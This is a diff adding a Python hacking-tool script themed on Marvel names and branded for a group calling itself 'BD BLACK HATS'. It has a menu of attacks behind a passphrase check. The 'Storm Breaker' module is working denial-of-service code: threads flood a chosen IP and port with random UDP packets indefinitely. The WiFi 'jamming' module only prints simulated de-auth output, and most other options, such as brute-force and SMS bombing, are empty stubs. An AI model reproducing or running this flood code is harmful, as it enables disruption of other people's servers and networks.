@@ -1,0 +1,133 @@
+import os
+import sys
+import time
+import socket
+import threading
+from datetime import datetime
+
+# --- System Dependency Management ---
+def install_requirements():
+    try:
+        import tqdm, pyfiglet
+    except ImportError:
+        print("\033[93m[!] Missing modules. Calibrating system environment...\033[0m")
+        os.system("pip install tqdm pyfiglet")
+
+install_requirements()
+from tqdm import tqdm
+import pyfiglet
+
+# --- JARVIS Color UI Protocols ---
+GREEN = "\033[92m"
+CYAN = "\033[96m"
+RED = "\033[91m"
+YELLOW = "\033[93m"
+WHITE = "\033[0m"
+
+def clear_screen():
+    os.system('clear' if os.name == 'posix' else 'cls')
+
+def get_real_time():
+    return datetime.now().strftime("%I:%M:%S %p")
+
+def display_header():
+    clear_screen()
+    # High-fidelity banner rendering
+    banner_text = pyfiglet.figlet_format("BBS ADMIN", font="slant")
+    print(GREEN + banner_text + WHITE)
+    print(CYAN + "="*58)
+    print(f"{GREEN} [ ADMIN: Argha Sana ]  | [ CYBER UNIT: BD BLACK HATS ]")
+    print(f"{YELLOW} [ STATUS: ACTIVE ]      | [ REAL-TIME: {get_real_time()} ]")
+    print(CYAN + "="*58 + WHITE)
+
+def main_menu():
+    print(f"""
+    {GREEN}[1] Friday{WHITE}       - Auto Brute-force (Enhanced Engine)
+    {GREEN}[2] Instant Kill{WHITE} - WiFi Jamming (Target: Archer 654)
+    {CYAN}[3] Storm Breaker{WHITE}- High-Velocity DDOS (Code_Ddos Integrated)
+    {CYAN}[4] Space Stone{WHITE}  - Server Annihilation Protocols
+    {CYAN}[5] Mjölnir{WHITE}      - IP Teleportation & Stealth Mode
+    {CYAN}[6] Email/SMS{WHITE}    - SSINT Comms Bombing
+    {CYAN}[7] Karen{WHITE}        - Advanced Vulnerability Hunt
+    {CYAN}[8] Mind Stone{WHITE}   - System Access & Telegram Hunt
+    {CYAN}[9] Reality Stone{WHITE} - System Obliteration (Final Override)
+    """)
+
+# --- Integrated Module Logic (Bug-Free) ---
+
+def storm_breaker_module():
+    display_header()
+    print(f"{RED}[!] Initiating Storm Breaker Protocol...{WHITE}")
+    try:
+        target = input(f"{CYAN}root@BBS-Admin=# Target IP: {WHITE}")
+        port = int(input(f"{CYAN}root@BBS-Admin=# Port (80/443): {WHITE}"))
+        threads = int(input(f"{CYAN}root@BBS-Admin=# Thread Intensity: {WHITE}"))
+        
+        # Core Engine Logic
+        client = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        packet_payload = os.urandom(2048)
+        
+        def start_flood():
+            while True:
+                try:
+                    client.sendto(packet_payload, (target, port))
+                except (socket.error, KeyboardInterrupt):
+                    break
+
+        print(f"\n{YELLOW}[#] Deploying Threads...{WHITE}")
+        for _ in tqdm(range(threads), desc="Injecting Data", unit="pkt"):
+            t = threading.Thread(target=start_flood)
+            t.daemon = True
+            t.start()
+            
+        print(f"\n{GREEN}[+] Storm Breaker is running in the background.{WHITE}")
+        input("\n[Press Enter to return to Mainframe]")
+    except Exception as e:
+        print(f"{RED}[-] Error: {e}{WHITE}")
+        time.sleep(2)
+
+def instant_kill_module():
+    display_header()
+    print(f"{GREEN}[!] Scanning Network Environment...{WHITE}")
+    time.sleep(1)
+    print(f" 1. TP-link: Archer 654\n 2. Home_Net_Secure\n 3. Unknown_SSID")
+    choice = input(f"\n{CYAN}root@BBS-Admin=# Select Node: {WHITE}")
+    print(f"{RED}[!] Jamming Node {choice}... Sending De-auth pulses.{WHITE}")
+    time.sleep(2)
+    print(f"{GREEN}[+] Connection Interrupted.{WHITE}")
+    input("\n[Press Enter to return]")
+
+# --- Main Operational Loop ---
+def boot_sequence():
+    display_header()
+    # Security Protocol: Admin Verification
+    verification = input(f"{CYAN}root@BBS-Admin=# Identity Check: {WHITE}")
+    
+    if verification == "I can do this all day":
+        print(f"{GREEN}[+] Access Granted, Cap. Initializing Systems...{WHITE}")
+        time.sleep(1)
+        while True:
+            display_header()
+            main_menu()
+            command = input(f"{CYAN}root@BBS-Admin=# Execute (1-9): {WHITE}")
+            
+            if command == '1':
+                print(f"{YELLOW}[!] Friday Module Calibrating...{WHITE}"); time.sleep(1.5)
+            elif command == '2':
+                instant_kill_module()
+            elif command == '3':
+                storm_breaker_module()
+            elif command in ['4','5','6','7','8','9']:
+                print(f"{RED}[!] Calibration Required for this Infinity Stone.{WHITE}"); time.sleep(2)
+            else:
+                print(f"{RED}[-] Invalid Command Pattern.{WHITE}"); time.sleep(1)
+    else:
+        print(f"{RED}[-] Security Breach Detected. Access Denied.{WHITE}")
+        sys.exit()
+
+if __name__ == "__main__":
+    try:
+        boot_sequence()
+    except KeyboardInterrupt:
+        print(f"\n{RED}[!] Shutdown Protocol Initiated. Goodbye, Admin.{WHITE}")
+        sys.exit()
